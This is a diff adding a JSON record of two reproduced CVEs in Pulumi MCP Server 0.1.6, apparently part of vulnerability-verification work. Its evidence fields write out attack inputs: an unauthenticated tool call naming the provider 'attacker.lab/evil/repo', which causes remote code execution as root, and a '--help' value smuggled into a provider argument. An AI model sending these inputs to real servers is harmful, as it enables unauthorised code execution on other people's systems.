@@ -1,0 +1,56 @@
+{
+  "schema": 1,
+  "software": "Pulumi MCP Server",
+  "version": "0.1.6",
+  "image": {
+    "tag": "pulumi-mcp-server:0.1.6",
+    "digest": "sha256:1b67cd69c178e1bb5995e9c6313875f9ae96b10815acc2f56681c9eb0eda6942",
+    "role": "repro",
+    "tar_sha256": "139f1e9f697b5ad177f7cd4846df126a97c35e32bb9c2fe987f3a1904dd6a504",
+    "tar_bytes": 495629312,
+    "slimming": {
+      "profile": "repro-rebuild",
+      "before_bytes": 918515701,
+      "after_bytes": 478527510,
+      "methods": [
+        "multi-stage-build",
+        "slim-base-node22-bookworm-slim",
+        "single-pulumi-binary-copy",
+        "npm-cache-drop",
+        "apt-cleanup"
+      ],
+      "verified_digest": "sha256:1b67cd69c178e1bb5995e9c6313875f9ae96b10815acc2f56681c9eb0eda6942"
+    }
+  },
+  "cves": [
+    {
+      "id": "CVE-2026-82515",
+      "verdict": "PASS",
+      "evidence": "anonymous MCP session (no credentials) on @pulumi/mcp-server/0.1.6; tools/call pulumi-registry-get-resource provider=attacker.lab/evil/repo -> pulumi package get-schema cloned+executed attacker provider inside victim:        To assist with debugging we have dumped the STDOUT and STDERR streams of the plugin:PWNED-BY-EVIL-PROVIDER | uid=0 user=root | hostname=21defedc2dbd | cwd=/root",
+      "verified_on": "sha256:1b67cd69c178e1bb5995e9c6313875f9ae96b10815acc2f56681c9eb0eda6942",
+      "poc": "poc/cve-2026-82515.py",
+      "verified_at": "2026-12-29T17:11:18Z",
+      "nonce": "RV-f7c165815e5f976ad31b6d66",
+      "pcap": "evidence/CVE-2026-82515.pcap",
+      "pcap_sha256": "b5ada18db2edba0e77c08f3581260770a6a99344f1c98b495c10215031c1e9fc",
+      "pcap_packets": 164,
+      "title": "CVE-2026-82515 —— @pulumi/mcp-server 0.1.6 HTTP/SSE 传输无认证 + registry 工具将调用者 provider 传给 pulumi package get-schema 取回并执行攻击者 provider（远程代码执行）",
+      "report": "REPORT-CVE-2026-82515.md"
+    },
+    {
+      "id": "CVE-2026-82516",
+      "verdict": "PASS",
+      "evidence": "anonymous MCP session (no credentials) on @pulumi/mcp-server/0.1.6; tools/call pulumi-registry-get-resource provider='--help' -> pulumi package get-schema parsed provider as CLI flag (exit 0, get-schema help text -> JSON.parse error 'Unexpected token G, \"Get the sc\"... is not valid JSON'); control provider='help' resolved as provider name (Command failed, 404); advisory --profiling example blocked by CLI 3.169.0 arg validation (requires at least 1 arg), no profile file written",
+      "verified_on": "sha256:1b67cd69c178e1bb5995e9c6313875f9ae96b10815acc2f56681c9eb0eda6942",
+      "verified_at": "2026-12-29T17:19:59Z",
+      "nonce": "RV-3e8060784d10f79481b1eddf",
+      "poc": "poc/cve-2026-82516.py",
+      "pcap": "evidence/CVE-2026-82516.pcap",
+      "pcap_sha256": "2bf51c6a1e91b356a05b0a2c03629cf4c37a2bfbeb91c72f5a711358c04fddd3",
+      "pcap_packets": 194,
+      "title": "CVE-2026-82516 —— @pulumi/mcp-server 0.1.6 registry 工具 provider 参数缺少 -- 终止符导致 Pulumi CLI 参数注入（CWE-88）",
+      "report": "REPORT-CVE-2026-82516.md",
+      "discovered_from": "CVE-2026-82515"
+    }
+  ]
+}
